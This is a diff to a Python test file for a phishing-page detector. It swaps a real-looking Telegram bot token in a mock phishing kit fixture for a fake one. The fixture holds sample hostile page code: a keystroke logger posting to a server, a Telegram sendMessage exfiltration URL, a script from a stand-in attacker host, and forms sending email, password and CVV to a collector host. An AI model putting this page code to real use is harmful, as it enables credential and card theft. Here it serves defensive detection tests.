@@ -47,20 +47,24 @@ class DNSClientTests(unittest.TestCase):
         self.assertEqual(parse_response(packet, 5, "missing.example", "A").rcode, "NXDOMAIN")
 
 
+# Not a real credential: built at runtime so no token-shaped string sits in the source
+# (secret scanners flag those). It only has to match the detector's bot-URL pattern.
+FAKE_BOT_TOKEN = "123456789:" + "NOT-A-REAL-TOKEN-" + "x" * 8
+
 PHISHING_KIT = """
 <html><head><title>Sign in to your account</title>
 <script src="https://code.jquery.com/jquery.js"></script>
 <script src="https://cdn.evil-kit.top/k.js"></script>
 <script>
 gtag('config', 'G-ABCDEF1234');
-var token = "https://api.telegram.org/bot123456789:AAHdqTcvCH1vGWJxfSeofSAs0K5PALDsaw/sendMessage";
+var token = "https://api.telegram.org/botFAKE_BOT_TOKEN/sendMessage";
 document.addEventListener('keydown', function(e){ buf += e.key; fetch('/k', {method:'POST', body: buf}); });
 document.addEventListener('contextmenu', e => e.preventDefault());
 </script></head>
 <body><form action="https://collector.example.net/post.php" method="post">
 <input type="email" name="email"><input type="password" name="pass"><input name="cvv">
 </form><form action="mailto:drop@example.org"><input name="x"></form></body></html>
-"""
+""".replace("FAKE_BOT_TOKEN", FAKE_BOT_TOKEN)
 
 BENIGN = """
 <html><head><title>Example Domain</title><script src="https://www.googletagmanager.com/gtag/js"></script></head>
@@ -78,7 +82,7 @@ class PageIntelTests(unittest.TestCase):
         self.assertIn("disable_right_click", finding_ids)
         evidence = next(f["evidence"] for f in intel["script_findings"] if f["id"] == "telegram_exfiltration")
         self.assertIn("<redacted>", evidence)
-        self.assertNotIn("AAHdqTcv", evidence)
+        self.assertNotIn("NOT-A-REAL-TOKEN", evidence)
 
         self.assertEqual(intel["form_action_hosts"], ["collector.example.net"])
         self.assertTrue(intel["form_to_email"])
